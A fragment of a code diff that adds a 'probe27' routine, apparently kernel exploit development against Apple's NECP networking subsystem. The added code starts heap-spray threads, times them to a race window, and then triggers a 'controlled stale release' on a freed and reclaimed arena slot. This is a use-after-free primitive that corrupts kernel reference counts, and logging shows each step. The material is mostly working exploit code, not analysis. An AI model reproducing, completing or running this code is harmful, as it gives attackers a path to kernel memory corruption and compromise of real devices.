+                g_p26_spray_ready[i] = 0;
+                g_p26_spray_uaddrs[i] = 0;
+                g_p26_rm_ok_idx[i] = 0;
+                g_p26_flow_ok_idx[i] = 0;
+            }
+            int per2 = fd_budget / P26_SPRAY_THREADS;
+            if (per2 < 1) per2 = 1;
+            if (per2 * P26_SPRAY_THREADS > P26_SPRAY_CAP) per2 = P26_SPRAY_CAP / P26_SPRAY_THREADS;
+            int iv2 = (int)(1550000.0 / (double)per2);
+            if (iv2 > 200000) iv2 = 200000;
+            pthread_mutex_lock(&g_p26_gate_mu);
+            g_p26_gate = 0;
+            pthread_mutex_unlock(&g_p26_gate_mu);
+            static struct p26_spray_arg sargs2[P26_SPRAY_THREADS];
+            pthread_t sth2[P26_SPRAY_THREADS];
+            int sstarted2 = 0;
+            for (int i = 0; i < P26_SPRAY_THREADS; i++) {
+                sargs2[i].tid = i;
+                sargs2[i].quota = per2;
+                sargs2[i].interval_us = iv2;
+                if (pthread_create(&sth2[i], NULL, p26_spray_thread, &sargs2[i]) == 0) sstarted2++;
+            }
+            [[ProbeLog shared] log:@"probe27: B%d pool2 threads=%d per=%d iv=%d; sleeping to t_arm+9.9s (now t_arm+%.3f) t=%.3f",
+                attempt, sstarted2, per2, iv2, vnl_now() - t_arm, vnl_now() - ta];
+            double gate_t = t_arm + 9.9;
+            double nowg = vnl_now();
+            if (nowg < gate_t) usleep((useconds_t)((gate_t - nowg) * 1000000.0));
+            p26_gate_set(1);
+            for (int i = 0; i < sstarted2; i++) pthread_join(sth2[i], NULL);
+            double t_done2 = vnl_now() - t_arm;
+            [[ProbeLog shared] log:@"probe27: B%d pool2 burst done t_arm+%.3f staged=%d flow_ok=%d flow_fail=%d (callout fired in [10,11]s: naiX unlinked+freed cleanly, flow2 stats_arena dangling; pool2 nai may reclaim slot) t=%.3f",
+                attempt, t_done2, atomic_load(&g_p26_staged), atomic_load(&g_p26_flow_ok), atomic_load(&g_p26_flow_fail), vnl_now() - ta];
+
+            // step 5: stale release via REMOVE_FLOW flow2 -> necp_arena_info_release(slot P) on reclaimed naiY
+            errno = 0;
+            long srel = p26_remove_flow(sfdX, reg2);
+            int srele = errno;
+            [[ProbeLog shared] log:@"probe27: B%d STALE RELEASE remove flow2 r=%ld e=%d (r=0 => slot reclaimed by live naiY: use_count 3->2, no panic, controlled extra release) t=%.3f",
+                attempt, srel, srele, vnl_now() - ta];
+            close(sfdX);
+            [[ProbeLog shared] log:@"probe27: B%d fdX closed; CONTROLLED STALE RELEASE COMPLETE (pool2 fds left open) t=%.3f",
+                attempt, vnl_now() - ta];
+            return;
         }
     }
 
-    [[ProbeLog shared] log:@"probe26: all attempts completed without panic"];
+    [[ProbeLog shared] log:@"probe27: all attempts completed without panic"];
 }
